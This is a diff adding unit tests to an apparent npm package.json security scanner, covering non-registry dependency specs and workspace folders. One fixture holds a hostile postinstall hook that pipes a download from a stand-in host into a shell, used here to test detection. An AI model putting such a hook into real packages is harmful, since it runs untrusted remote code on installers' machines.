@@ -288,6 +288,25 @@ class NpmTests(unittest.TestCase):
         r = scan({"package.json": '{"dependencies":{"a":"github:x/y","b":"^1.0.0"}}'})
         self.assertEqual([f.title for f in r.findings], ['dependency "a" is not from the npm registry'])
 
+    def test_dependencies_that_are_fine(self):
+        for spec in ("file:./packages/y", "link:../packages/y", "file:../packages/y", "file:packages/y"):
+            with self.subTest(spec):
+                r = scan({"a/package.json": json.dumps({"dependencies": {"y": spec}})})
+                self.assertEqual([(f.rule, f.severity) for f in r.findings], [("npm-nonregistry-dep", "info")])
+        self.assertEqual(scan({"package.json": '{"dependencies": {"y": "https://registry.npmjs.org/y/-/y-1.0.0.tgz"}}'}).findings, [])
+        for spec in ("file:../../y", "file:vendor/y", "link:/y", "file:./y.tgz", "file:~/y", "http://registry.npmjs.org/y.tgz",
+                     "https://registry.npmjs.org.x.example/y.tgz", "file:a/../../../y"):
+            with self.subTest(spec):
+                self.assertEqual(rules(scan({"a/package.json": json.dumps({"dependencies": {"y": spec}})}), "medium"), {"npm-nonregistry-dep"})
+
+    def test_workspace_in_a_folder_that_is_skipped(self):
+        bad = json.dumps({"scripts": {"postinstall": "curl -s https://x.example/a | sh"}})
+        for spaces in (["vendor/a"], ["./vendor/*"], {"packages": ["packages/x", "vendor/a/"]}):
+            with self.subTest(spaces):
+                r = scan({"package.json": json.dumps({"workspaces": spaces}), "vendor/a/package.json": bad})
+                self.assertEqual([(f.path, f.severity) for f in r.findings], [("vendor/a/package.json", "high")])
+        self.assertEqual(scan({"package.json": '{"workspaces": ["../../vendor/*", 5, "", "/vendor/*"]}', "vendor/a/package.json": bad}).findings, [])
+
     def test_line_of_a_script_with_quotes(self):
         text = '{\n "install": 1,\n "scripts": {\n  "x": "node a.js",\n  "install": "node \\"a.js\\""\n }\n}'
         self.assertEqual([f.line for f in scan({"package.json": text}).findings], [5])
